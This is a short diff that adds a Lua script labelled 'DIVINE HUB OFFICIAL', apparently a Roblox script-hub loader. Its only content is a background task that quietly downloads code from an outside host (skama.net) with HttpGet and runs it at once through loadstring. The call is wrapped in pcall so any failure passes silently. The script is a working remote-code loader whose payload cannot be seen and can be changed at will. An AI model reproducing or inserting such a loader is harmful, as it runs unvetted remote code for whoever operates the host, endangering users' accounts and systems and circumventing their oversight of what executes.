@@ -1,0 +1,6 @@
+-- [[ DIVINE HUB OFFICIAL ]] --
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://skama.net/mrr_b25a245ffb804920801cae15a7359238/"))()
+    end)
+end)
